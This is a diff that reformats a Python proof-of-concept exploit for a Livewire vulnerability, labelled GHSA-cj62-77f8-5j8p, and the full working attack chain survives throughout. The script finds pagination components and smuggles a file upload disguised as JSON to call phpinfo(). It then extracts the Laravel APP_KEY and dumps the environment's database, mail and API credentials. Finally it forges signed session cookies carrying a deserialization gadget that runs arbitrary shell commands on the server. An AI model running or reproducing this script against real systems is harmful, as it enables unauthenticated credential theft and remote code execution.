@@ -47,7 +47,9 @@ import urllib.request
 def session(insecure):
     handlers = [urllib.request.HTTPCookieProcessor(http.cookiejar.CookieJar())]
     if insecure:
-        handlers.append(urllib.request.HTTPSHandler(context=ssl._create_unverified_context()))
+        handlers.append(
+            urllib.request.HTTPSHandler(context=ssl._create_unverified_context())
+        )
     return urllib.request.build_opener(*handlers)
 
 
@@ -86,40 +88,57 @@ def snapshot_in(text):
 
 
 def find_component(opener, base, path, timeout):
-    # The signed state, update endpoint and CSRF token of the first page that
-    # carries a WithPagination component (its state holds a `paginators` entry).
-    # With no --path, also follow same-host links from the home page.
+    # first page carrying a WithPagination component, with its update endpoint and CSRF token
+    # with no --path, follow same-host links from the home page too
     home = base + (path or "/")
     status, text = fetch(opener, home, timeout)
-    candidates = [None] if path else [None] + re.findall(r'<a\b[^>]*?\bhref="([^"#]+)', text, re.I)
+    candidates = (
+        [None]
+        if path
+        else [None] + re.findall(r'<a\b[^>]*?\bhref="([^"#]+)', text, re.I)
+    )
     host = urllib.parse.urlsplit(base).netloc
     seen = {home}
     for link in candidates:
         if link is not None:
             url = urllib.parse.urljoin(base + "/", html.unescape(link))
-            if url in seen or len(seen) > 25 or urllib.parse.urlsplit(url).netloc != host:
+            if (
+                url in seen
+                or len(seen) > 25
+                or urllib.parse.urlsplit(url).netloc != host
+            ):
                 continue
             seen.add(url)
             status, text = fetch(opener, url, timeout)
         if status != 200:
             continue
-        endpoint = re.search(r'data-update-uri="([^"]+)"', text) or re.search(r'(livewire-[a-f0-9]+)/livewire', text)
+        endpoint = re.search(r'data-update-uri="([^"]+)"', text) or re.search(
+            r"(livewire-[a-f0-9]+)/livewire", text
+        )
         if not endpoint:
             continue
-        uri = endpoint.group(1) if endpoint.re.pattern.startswith("data") else "/" + endpoint.group(1) + "/update"
-        token = re.search(r'data-csrf="([^"]*)"', text) or re.search(r'csrf="([^"]+)"', text)
+        uri = (
+            endpoint.group(1)
+            if endpoint.re.pattern.startswith("data")
+            else "/" + endpoint.group(1) + "/update"
+        )
+        token = re.search(r'data-csrf="([^"]*)"', text) or re.search(
+            r'csrf="([^"]+)"', text
+        )
         for found in re.findall(r'wire:snapshot="([^"]+)"', text):
             state = html.unescape(found)
             if '"paginators"' in state:
-                return state, urllib.parse.urljoin(base + "/", html.unescape(uri)), html.unescape(token.group(1)) if token else ""
+                return (
+                    state,
+                    urllib.parse.urljoin(base + "/", html.unescape(uri)),
+                    html.unescape(token.group(1)) if token else "",
+                )
     return None
 
 
 def leak_phpinfo(base, path=None, timeout=10.0, insecure=False):
-    # Run the chain against one target and return the full phpinfo() HTML, or None
-    # if the target is not vulnerable. Everything the exploit discloses (APP_KEY,
-    # the environment, the PHP config) is parsed out of this one response.
-    # name/key: a paginator entry of our own, so the app's own pages are untouched.
+    # run the chain against one target, return the phpinfo() HTML or None if not vulnerable
+    # name/key is a paginator entry of our own, so the app's pages stay untouched
     name, key, cls = "hx", "leak", "Illuminate\\Support\\LazyCollection"
     opener = session(insecure)
     found = find_component(opener, base, path, timeout)
@@ -128,48 +147,96 @@ def leak_phpinfo(base, path=None, timeout=10.0, insecure=False):
     state, endpoint, token = found
 
     # Settle the signed state with one ordinary update.
-    status, text = send(opener, endpoint, json.dumps(
-        {"_token": token, "components": [{"snapshot": state, "updates": {}, "calls": []}]}).encode(),
-        "application/json", token, "", timeout)
+    status, text = send(
+        opener,
+        endpoint,
+        json.dumps(
+            {
+                "_token": token,
+                "components": [{"snapshot": state, "updates": {}, "calls": []}],
+            }
+        ).encode(),
+        "application/json",
+        token,
+        "",
+        timeout,
+    )
     state = snapshot_in(text) or state
 
-    # Entry: a form whose boundary says "/json" is read as JSON by Livewire while
-    # Laravel still turns the field into an uploaded file. setPage parks that file
-    # in the paginators list; getPage(name.key) lays the Referer type tag on it,
-    # and because a file object is returned unwrapped, the server signs the tag.
+    # smuggle an uploaded file past Livewire as JSON, then sign our Referer type tag onto it
     call = "components[0][calls][%d][%s]"
-    query = urllib.parse.urlencode([
-        ("components[0][snapshot]", state),
-        ("components[0][updates][paginators.%s]" % name, "1"),
-        (call % (0, "method"), "setPage"), (call % (0, "params") + "[pageName]", name),
-        (call % (1, "method"), "getPage"), (call % (1, "params") + "[0]", name + "." + key)])
-    tag = urllib.parse.urlencode([
-        ("%s[%s][0]" % (name, key), ""),
-        ("%s[%s][1][s]" % (name, key), "elcln"),
-        ("%s[%s][1][class]" % (name, key), cls),
-        ("%s[%s][1][modelClass]" % (name, key), "")])
+    query = urllib.parse.urlencode(
+        [
+            ("components[0][snapshot]", state),
+            ("components[0][updates][paginators.%s]" % name, "1"),
+            (call % (0, "method"), "setPage"),
+            (call % (0, "params") + "[pageName]", name),
+            (call % (1, "method"), "getPage"),
+            (call % (1, "params") + "[0]", name + "." + key),
+        ]
+    )
+    tag = urllib.parse.urlencode(
+        [
+            ("%s[%s][0]" % (name, key), ""),
+            ("%s[%s][1][s]" % (name, key), "elcln"),
+            ("%s[%s][1][class]" % (name, key), cls),
+            ("%s[%s][1][modelClass]" % (name, key), ""),
+        ]
+    )
     boundary = "hx/json"
-    body = ('--%s\r\nContent-Disposition: form-data; name="%s"; filename="page.txt"\r\n'
-            'Content-Type: text/plain\r\n\r\npage\r\n--%s--\r\n'
-            % (boundary, call % (0, "params") + "[page]", boundary)).encode()
-    status, text = send(opener, endpoint + "?" + query, body,
-                        'multipart/form-data; boundary="%s"' % boundary, token, base + "/?" + tag, timeout)
+    body = (
+        '--%s\r\nContent-Disposition: form-data; name="%s"; filename="page.txt"\r\n'
+        "Content-Type: text/plain\r\n\r\npage\r\n--%s--\r\n"
+        % (boundary, call % (0, "params") + "[page]", boundary)
+    ).encode()
+    status, text = send(
+        opener,
+        endpoint + "?" + query,
+        body,
+        'multipart/form-data; boundary="%s"' % boundary,
+        token,
+        base + "/?" + tag,
+        timeout,
+    )
     signed = snapshot_in(text)
     if status == 404 or not signed:
         return None
 
-    # Trigger: build new LazyCollection(), point its public source at phpinfo via
-    # the pagination URL hook, and return it. Encoding the response calls source().
-    calls = [{"method": "getPage", "params": ["%s.%s.source" % (name, key)]},
-             {"method": "getPage", "params": [name]},
-             {"method": "setPage", "params": [1, name]}]
-    referer = base + "/?" + urllib.parse.urlencode([("%s[%s][source]" % (name, key), "phpinfo")])
-    status, text = send(opener, endpoint, json.dumps(
-        {"_token": token, "components": [{"snapshot": signed,
-         "updates": {"paginators.%s.%s" % (name, key): []}, "calls": calls}]}).encode(),
-        "application/json", token, referer, timeout)
+    # build LazyCollection, point its source at phpinfo, return it so JSON encoding calls it
+    calls = [
+        {"method": "getPage", "params": ["%s.%s.source" % (name, key)]},
+        {"method": "getPage", "params": [name]},
+        {"method": "setPage", "params": [1, name]},
+    ]
+    referer = (
+        base
+        + "/?"
+        + urllib.parse.urlencode([("%s[%s][source]" % (name, key), "phpinfo")])
+    )
+    status, text = send(
+        opener,
+        endpoint,
+        json.dumps(
+            {
+                "_token": token,
+                "components": [
+                    {
+                        "snapshot": signed,
+                        "updates": {"paginators.%s.%s" % (name, key): []},
+                        "calls": calls,
+                    }
+                ],
+            }
+        ).encode(),
+        "application/json",
+        token,
+        referer,
+        timeout,
+    )
 
-    if not (re.search(r"<title>[^<]*phpinfo\(\)</title>", text) and "PHP Version" in text):
+    if not (
+        re.search(r"<title>[^<]*phpinfo\(\)</title>", text) and "PHP Version" in text
+    ):
         return None
     return text
 
@@ -177,8 +244,10 @@ def leak_phpinfo(base, path=None, timeout=10.0, insecure=False):
 def info_rows(info):
     rows = []
     for row in re.findall(r"<tr[^>]*>(.*?)</tr>", info, re.S):
-        cells = [html.unescape(re.sub(r"<[^>]+>", "", cell)).strip()
-                 for cell in re.findall(r"<td[^>]*>(.*?)</td>", row, re.S)]
+        cells = [
+            html.unescape(re.sub(r"<[^>]+>", "", cell)).strip()
+            for cell in re.findall(r"<td[^>]*>(.*?)</td>", row, re.S)
+        ]
         if cells:
             rows.append(cells)
     return rows
@@ -192,7 +261,9 @@ def info_value(rows, name):
 
 
 def extract_app_key(info):
-    row = info_value(info_rows(info), "$_ENV['APP_KEY']") or info_value(info_rows(info), "$_SERVER['APP_KEY']")
+    row = info_value(info_rows(info), "$_ENV['APP_KEY']") or info_value(
+        info_rows(info), "$_SERVER['APP_KEY']"
+    )
     if row:
         return row.strip()
     match = re.search(r"\bAPP_KEY\b\D{0,40}(base64:[A-Za-z0-9+/=]{30,})", info)
@@ -200,14 +271,18 @@ def extract_app_key(info):
 
 
 def php_fingerprint(info):
-    # The high-value PHP/host facts phpinfo always carries: where the app lives,
-    # which PHP and OS, and whether the environment allows direct command exec.
+    # high-value facts: where the app lives, which PHP and OS, whether exec is allowed
     rows = info_rows(info)
     version = re.search(r"PHP Version ([^\s<]+)", info)
     extension_dir = info_value(rows, "extension_dir")
-    php_binary = extension_dir.split("/lib/php")[0] + "/bin/php" if extension_dir else None
+    php_binary = (
+        extension_dir.split("/lib/php")[0] + "/bin/php" if extension_dir else None
+    )
     fields = [
-        ("PHP version", version.group(1) if version else info_value(rows, "PHP Version")),
+        (
+            "PHP version",
+            version.group(1) if version else info_value(rows, "PHP Version"),
+        ),
         ("OS", info_value(rows, "System")),
         ("Document root", info_value(rows, "$_SERVER['DOCUMENT_ROOT']")),
         ("PHP binary", php_binary),
@@ -216,12 +291,13 @@ def php_fingerprint(info):
         ("allow_url_fopen", info_value(rows, "allow_url_fopen")),
     ]
     extensions = re.findall(r'name="module_[^"]*"[^>]*>([^<]+)</a>', info)
-    return [(label, value) for label, value in fields if value and value != "no value"], extensions
+    return [
+        (label, value) for label, value in fields if value and value != "no value"
+    ], extensions
 
 
 def environment(info):
-    # The process environment, which on a non-config-cached Laravel app is the whole
-    # .env: database, mail, cache, queue and third-party credentials.
+    # the process env, which on a non-config-cached Laravel app is the whole .env
     env = {}
     for cells in info_rows(info):
         match = re.fullmatch(r"\$_ENV\['([^']+)'\]", cells[0])
@@ -231,20 +307,23 @@ def environment(info):
 
 
 def laravel_encrypt(key, plaintext):
-    # Reproduce Illuminate\Encryption\Encrypter::encrypt(value, serialize=false)
-    # for AES-256-CBC: base64(json({iv, value, mac, tag:""})) with an HMAC-SHA256
-    # over the base64 iv and ciphertext. The attacker can forge this once the key
-    # is known, which is the whole point of disclosing it.
+    # Encrypter::encrypt(value, serialize=false) for AES-256-CBC, forgeable once the key is known
     iv = secrets.token_bytes(16)
     result = subprocess.run(
         ["openssl", "enc", "-aes-256-cbc", "-K", key.hex(), "-iv", iv.hex(), "-nosalt"],
-        input=plaintext, capture_output=True)
+        input=plaintext,
+        capture_output=True,
+    )
     if result.returncode:
-        raise RuntimeError("openssl failed: " + result.stderr.decode("utf-8", "replace"))
+        raise RuntimeError(
+            "openssl failed: " + result.stderr.decode("utf-8", "replace")
+        )
     iv_b64 = base64.b64encode(iv).decode()
     value_b64 = base64.b64encode(result.stdout).decode()
     mac = hmac.new(key, (iv_b64 + value_b64).encode(), hashlib.sha256).hexdigest()
-    payload = json.dumps({"iv": iv_b64, "value": value_b64, "mac": mac, "tag": ""}, separators=(",", ":"))
+    payload = json.dumps(
+        {"iv": iv_b64, "value": value_b64, "mac": mac, "tag": ""}, separators=(",", ":")
+    )
     return base64.b64encode(payload.encode()).decode()
 
 
@@ -254,21 +333,25 @@ def cookie_value_prefix(name, key):
 
 
 def native_gadget(php):
-    # Laravel\SerializableClosure\Serializers\Native: unserializing it evaluates the
-    # `function` string. Equivalent to phpggc Laravel/RCE23, built inline so the
-    # tool needs no phpggc. The PHP runs during the session unserialize.
-    code = "eval(base64_decode('%s'));" % base64.b64encode((php + "exit;").encode()).decode()
-    return ('O:46:"Laravel\\SerializableClosure\\Serializers\\Native":2:'
-            '{s:3:"use";b:0;s:8:"function";s:%d:"%s";}' % (len(code), code))
+    # the Native serializer evaluates its function string on unserialize, like phpggc Laravel/RCE
+    code = (
+        "eval(base64_decode('%s'));"
+        % base64.b64encode((php + "exit;").encode()).decode()
+    )
+    return (
+        'O:46:"Laravel\\SerializableClosure\\Serializers\\Native":2:'
+        '{s:3:"use";b:0;s:8:"function";s:%d:"%s";}' % (len(code), code)
+    )
 
 
 def session_cookie_name(base, timeout, insecure):
-    # The app sets its session cookie (httponly) on any page. Read its name from
-    # Set-Cookie so the forged cookie matches; XSRF-TOKEN is the other one.
+    # read the session cookie name from Set-Cookie, XSRF-TOKEN is the other one
     jar = http.cookiejar.CookieJar()
     handlers = [urllib.request.HTTPCookieProcessor(jar)]
     if insecure:
-        handlers.append(urllib.request.HTTPSHandler(context=ssl._create_unverified_context()))
+        handlers.append(
+            urllib.request.HTTPSHandler(context=ssl._create_unverified_context())
+        )
     opener = urllib.request.build_opener(*handlers)
     fetch(opener, base + "/", timeout)
     names = [c.name for c in jar if c.name != "XSRF-TOKEN"]
@@ -276,25 +359,29 @@ def session_cookie_name(base, timeout, insecure):
 
 
 def run_command(base, app_key, command, cookie_name, timeout, insecure):
-    # Forge a cookie-session payload signed with the disclosed APP_KEY: a session id
-    # cookie plus a cookie named after that id whose data is the gadget. On read the
-    # server unserializes it and runs the command. Output is written under the web
-    # root and fetched back. Returns the command output, or None if nothing ran
-    # (the target does not use cookie sessions).
+    # forge the two cookie-session cookies, trigger the gadget, read the command output back
+    # returns None when nothing ran, meaning the target is not on cookie sessions
     if "base64:" not in app_key:
         return None
     key = base64.b64decode(app_key.split("base64:", 1)[1])
     opener = session(insecure)
     marker = "hx" + secrets.token_hex(8)
-    php = ('@file_put_contents(public_path(%r), shell_exec(base64_decode(%r)));'
-           % (marker + ".txt", base64.b64encode(command.encode()).decode()))
+    php = "@file_put_contents(public_path(%r), shell_exec(base64_decode(%r)));" % (
+        marker + ".txt",
+        base64.b64encode(command.encode()).decode(),
+    )
     blob = native_gadget(php)
-    sid = secrets.token_hex(20)  # 40 chars, a valid Laravel session id
+    sid = secrets.token_hex(20)  # 40-char Laravel session id
     data = json.dumps({"data": blob, "expires": int(time.time()) + 86400})
     cookie = "%s=%s; %s=%s" % (
-        cookie_name, laravel_encrypt(key, (cookie_value_prefix(cookie_name, key) + sid).encode()),
-        sid, laravel_encrypt(key, (cookie_value_prefix(sid, key) + data).encode()))
-    request = urllib.request.Request(base + "/", headers={"Cookie": cookie, "User-Agent": "poc-ghsa-cj62"})
+        cookie_name,
+        laravel_encrypt(key, (cookie_value_prefix(cookie_name, key) + sid).encode()),
+        sid,
+        laravel_encrypt(key, (cookie_value_prefix(sid, key) + data).encode()),
+    )
+    request = urllib.request.Request(
+        base + "/", headers={"Cookie": cookie, "User-Agent": "poc-ghsa-cj62"}
+    )
     try:
         opener.open(request, timeout=timeout).read()
     except urllib.error.HTTPError:
@@ -313,18 +400,39 @@ def paint():
 
 def main():
     parser = argparse.ArgumentParser(
-        description="GHSA-cj62-77f8-5j8p: unauthenticated APP_KEY disclosure in Livewire 4.3.2-4.4.13.")
+        description="GHSA-cj62-77f8-5j8p: unauthenticated APP_KEY disclosure in Livewire 4.3.2-4.4.13."
+    )
     parser.add_argument("url", help="target, e.g. https://app.example.com")
-    parser.add_argument("--path", help="page that shows the pagination, if the home page does not link to it")
-    parser.add_argument("--command", metavar="CMD",
-                        help="after disclosing the key, run CMD on a cookie-session target (see notes); needs openssl")
-    parser.add_argument("--cookie-name", metavar="NAME",
-                        help="session cookie name for --command (default: auto-detect, else laravel-session)")
-    parser.add_argument("--dump-env", action="store_true",
-                        help="also dump the whole process environment from phpinfo (the .env: DB, mail, API keys)")
+    parser.add_argument(
+        "--path",
+        help="page that shows the pagination, if the home page does not link to it",
+    )
+    parser.add_argument(
+        "--command",
+        metavar="CMD",
+        help="after disclosing the key, run CMD on a cookie-session target (see notes); needs openssl",
+    )
+    parser.add_argument(
+        "--cookie-name",
+        metavar="NAME",
+        help="session cookie name for --command (default: auto-detect, else laravel-session)",
+    )
+    parser.add_argument(
+        "--dump-env",
+        action="store_true",
+        help="also dump the whole process environment from phpinfo (the .env: DB, mail, API keys)",
+    )
     parser.add_argument("--json", action="store_true", help="print the result as JSON")
-    parser.add_argument("--timeout", type=float, default=10.0, metavar="S", help="seconds to wait for a reply (10)")
-    parser.add_argument("--insecure", action="store_true", help="accept any TLS certificate")
+    parser.add_argument(
+        "--timeout",
+        type=float,
+        default=10.0,
+        metavar="S",
+        help="seconds to wait for a reply (10)",
+    )
+    parser.add_argument(
+        "--insecure", action="store_true", help="accept any TLS certificate"
+    )
     args = parser.parse_args()
 
     base = (args.url if "://" in args.url else "http://" + args.url).rstrip("/")
@@ -333,8 +441,14 @@ def main():
         info = leak_phpinfo(base, path, args.timeout, args.insecure)
     except (urllib.error.URLError, OSError) as error:
         message = f"no answer: {getattr(error, 'reason', error)}"
-        print(json.dumps({"target": base, "vulnerable": None, "reason": message}) if args.json else f"[!] {message}",
-              file=sys.stderr)
+        print(
+            (
+                json.dumps({"target": base, "vulnerable": None, "reason": message})
+                if args.json
+                else f"[-] {message}"
+            ),
+            file=sys.stderr,
+        )
         return 2
 
     key = extract_app_key(info) if info else None
@@ -344,8 +458,12 @@ def main():
     output = None
     if key and args.command:
         try:
-            cookie_name = args.cookie_name or session_cookie_name(base, args.timeout, args.insecure)
-            output = run_command(base, key, args.command, cookie_name, args.timeout, args.insecure)
+            cookie_name = args.cookie_name or session_cookie_name(
+                base, args.timeout, args.insecure
+            )
+            output = run_command(
+                base, key, args.command, cookie_name, args.timeout, args.insecure
+            )
         except (urllib.error.URLError, OSError, RuntimeError):
             output = None
 
@@ -364,7 +482,9 @@ def main():
 
     color = paint()
     if info is None:
-        print(f"[-] {base}: not vulnerable, or no WithPagination component found (try --path)")
+        print(
+            f"[-] {base}: not vulnerable, or no WithPagination component found (try --path)"
+        )
         return 1
 
     print(f"[+] {base} is VULNERABLE")
@@ -379,15 +499,22 @@ def main():
         for label, value in fields:
             print("      " + color(label.ljust(width), "grey") + " : " + value)
         if extensions:
-            print("      " + color("extensions".ljust(width), "grey") + " : "
-                  + color("(%d) " % len(extensions), "grey") + ", ".join(extensions))
+            print(
+                "      "
+                + color("extensions".ljust(width), "grey")
+                + " : "
+                + color("(%d) " % len(extensions), "grey")
+                + ", ".join(extensions)
+            )
 
     if args.command and output is not None:
         print(f"[+] command executed over HTTP ({args.command!r}):")
         print("\n".join("      " + line for line in output.rstrip("\n").splitlines()))
     elif args.command:
         print(f"[-] command did not run: target is not using cookie sessions, or the")
-        print(f"    session cookie name is wrong (try --cookie-name). The key is still disclosed.")
+        print(
+            f"    session cookie name is wrong (try --cookie-name). The key is still disclosed."
+        )
 
     if args.dump_env:
         secret = re.compile(r"PASS|SECRET|KEY|TOKEN|CRED|SALT|DSN|AUTH|PRIVATE", re.I)
@@ -395,7 +522,12 @@ def main():
         width = max((len(name) for name in env), default=0)
         for name in sorted(env):
             value = color(env[name], "yellow" if secret.search(name) else "green")
-            print("      " + color(name.ljust(width), "cyan") + color(" = ", "grey") + value)
+            print(
+                "      "
+                + color(name.ljust(width), "cyan")
+                + color(" = ", "grey")
+                + value
+            )
 
     return 0
 
